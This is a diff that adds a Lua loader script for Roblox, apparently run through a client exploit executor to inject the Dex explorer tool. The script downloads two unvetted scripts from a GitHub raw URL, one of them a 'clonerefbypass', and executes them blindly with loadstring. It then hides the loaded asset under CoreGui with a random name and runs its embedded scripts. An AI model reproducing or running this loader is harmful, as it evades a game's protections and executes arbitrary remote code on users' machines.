@@ -1,0 +1,118 @@
+repeat
+	task.wait()
+until game:IsLoaded()
+
+local Players = game:GetService("Players")
+local CoreGui = game:GetService("CoreGui")
+
+local safeCloneRef = (typeof(cloneref) == "function") and cloneref or function(obj)
+	return obj
+end
+
+local globalEnv = (typeof(getgenv) == "function") and getgenv() or _G
+
+local function safeLoadUrl(url)
+	local ok, src = pcall(function()
+		return game:HttpGet(url, true)
+	end)
+	if not ok or type(src) ~= "string" or src == "" then
+		warn("[Dex Loader] Failed to fetch:", url)
+		return nil
+	end
+
+	local fn, compileErr = loadstring(src)
+	if not fn then
+		warn("[Dex Loader] Compile error for", url, ":", compileErr)
+		return nil
+	end
+
+	local runOk, runErr = pcall(fn)
+	if not runOk then
+		warn("[Dex Loader] Runtime error in", url, ":", runErr)
+	end
+end
+
+safeLoadUrl("https://raw.githubusercontent.com/Staboab/brrrmoddediy/refs/heads/master/clonerefbypass")
+safeLoadUrl("https://raw.githubusercontent.com/Staboab/brrrmoddediy/refs/heads/master/by")
+
+local okObjects, objects = pcall(function()
+	return game:GetObjects("rbxassetid://9352453730")
+end)
+
+if not okObjects or type(objects) ~= "table" or not objects[1] then
+	warn("[Dex Loader] Failed to load Dex asset 9352453730.")
+	return
+end
+
+local staboaaaaaaaaaaaaaaa = objects[1]
+globalEnv.zazazaz = staboaaaaaaaaaaaaaaa
+
+local charset = {}
+for i = 48, 57 do table.insert(charset, string.char(i)) end
+for i = 65, 90 do table.insert(charset, string.char(i)) end
+for i = 97, 122 do table.insert(charset, string.char(i)) end
+
+local function randomCharacters(length)
+	local out = table.create(length)
+	for i = 1, length do
+		out[i] = charset[math.random(1, #charset)]
+	end
+	return table.concat(out)
+end
+
+staboaaaaaaaaaaaaaaa.Name = randomCharacters(math.random(8, 20))
+
+local parentOk = pcall(function()
+	staboaaaaaaaaaaaaaaa.Parent = safeCloneRef(CoreGui)
+end)
+if not parentOk then
+	local lp = Players.LocalPlayer
+	if lp and lp:FindFirstChild("PlayerGui") then
+		staboaaaaaaaaaaaaaaa.Parent = safeCloneRef(lp.PlayerGui)
+	end
+end
+
+local function giveOwnGlobals(func, targetScript)
+	local fenv = {}
+	local realFenv = { script = targetScript }
+	local mt = {}
+
+	mt.__index = function(_, key)
+		if realFenv[key] ~= nil then
+			return realFenv[key]
+		end
+		return getfenv(0)[key]
+	end
+
+	mt.__newindex = function(_, key, value)
+		if realFenv[key] ~= nil then
+			realFenv[key] = value
+		else
+			getfenv(0)[key] = value
+		end
+	end
+
+	setmetatable(fenv, mt)
+	setfenv(func, fenv)
+	return func
+end
+
+local function loadScripts(root)
+	if root:IsA("LocalScript") or root:IsA("Script") then
+		local source = root.Source
+		if type(source) == "string" and source ~= "" then
+			local compiled, err = loadstring(source, "=" .. root:GetFullName())
+			if compiled then
+				task.spawn(giveOwnGlobals(compiled, root))
+			else
+				warn("[Dex Loader] Failed to compile " .. root:GetFullName() .. ":", err)
+			end
+		end
+	end
+
+	for _, child in ipairs(root:GetChildren()) do
+		loadScripts(child)
+	end
+end
+
+loadScripts(staboaaaaaaaaaaaaaaa)
